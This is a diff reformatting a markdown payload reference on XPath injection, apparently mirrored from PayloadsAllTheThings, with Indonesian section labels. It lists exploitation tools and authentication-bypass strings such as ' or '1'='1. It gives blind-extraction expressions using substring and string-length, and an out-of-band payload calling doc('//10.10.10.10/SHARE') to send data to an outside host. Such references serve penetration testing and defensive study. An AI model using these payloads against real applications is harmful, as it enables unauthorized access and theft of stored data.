@@ -1,23 +1,29 @@
 # XPATH Injection
 
-Source page: https://hexbrainai.com/payloads/XPATH%20Injection
+---
 
-## Overview
+> Kategori: **Injection & Parsing** · Total Bab: **5** · Sumber: https://hexbrainai.com/payloads/XPATH%20Injection
+
+---
+
+## 1. Overview
 
 > XPath Injection is an attack technique used to exploit applications that construct XPath (XML Path Language) queries from user-supplied input to query or navigate XML documents.
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XPATH%20Injection/README.md#xpath-injection
 
-## Tools
+---
 
-- orf/xcat - Automate XPath injection attacks to retrieve documents
-- feakk/xxxpwn - Advanced XPath Injection Tool
-- aayla-secura/xxxpwn_smart - A fork of xxxpwn using predictive text
-- micsoftvn/xpath-blind-explorer
-- Harshal35/XmlChor - Xpath injection exploitation tool
+## 2. Tools
 
-Sources:
+- [orf/xcat](https://github.com/orf/xcat) - Automate XPath injection attacks to retrieve documents
+- [feakk/xxxpwn](https://github.com/feakk/xxxpwn) - Advanced XPath Injection Tool
+- [aayla-secura/xxxpwn_smart](https://github.com/aayla-secura/xxxpwn_smart) - A fork of xxxpwn using predictive text
+- [micsoftvn/xpath-blind-explorer](https://github.com/micsoftvn/xpath-blind-explorer)
+- [Harshal35/XmlChor](https://github.com/Harshal35/XMLCHOR) - Xpath injection exploitation tool
+
+**Referensi:**
 - https://github.com/orf/xcat
 - https://github.com/feakk/xxxpwn
 - https://github.com/aayla-secura/xxxpwn_smart
@@ -25,22 +31,17 @@ Sources:
 - https://github.com/Harshal35/XMLCHOR
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XPATH%20Injection/README.md#tools
 
-## Methodology
+---
+
+## 3. Methodology
 
 Similar to SQL injection, you want to terminate the query properly:
 
-ps1
-Copy
-
-```
+```shell
 string(//user[name/text()='" +vuln_var1+ "' and password/text()='" +vuln_var1+ "']/account/text())
 ```
 
-sql
-16 lines
-Copy
-
-```
+```sql
 ' or '1'='1
 ' or ''='
 x' or 1=1 or 'x'='y
@@ -59,25 +60,33 @@ x' or name()='username' or 'x'='y
 ') and starts-with(../password,'c
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XPATH%20Injection/README.md#methodology
 
-## Methodology > Blind Exploitation
+---
 
-1. Size of a string sql Copy and string - length(account) = SIZE_INT
-2. Access a character with substring , and verify its value the codepoints-to-string function sql 2 lines Copy 1 2 substring ( / / user [userid = 5 ] / username, 2 , 1 ) = CHAR_HERE substring ( / / user [userid = 5 ] / username, 2 , 1 ) = codepoints - to - string(INT_ORD_CHAR_HERE)
+## 4. Methodology > Blind Exploitation
 
-Sources:
+1. Size of a string
+   ```sql
+   and string-length(account)=SIZE_INT
+   ```
+2. Access a character with `substring`, and verify its value the `codepoints-to-string` function
+   ```sql
+   substring(//user[userid=5]/username,2,1)=CHAR_HERE
+   substring(//user[userid=5]/username,2,1)=codepoints-to-string(INT_ORD_CHAR_HERE)
+   ```
+
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XPATH%20Injection/README.md#blind-exploitation
 
-## Methodology > Out Of Band Exploitation
+---
 
-powershell
-Copy
+## 5. Methodology > Out Of Band Exploitation
 
-```
+```powershell
 http://example.com/?title=Foundation&type=*&rent_days=* and doc('//10.10.10.10/SHARE')
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XPATH%20Injection/README.md#out-of-band-exploitation
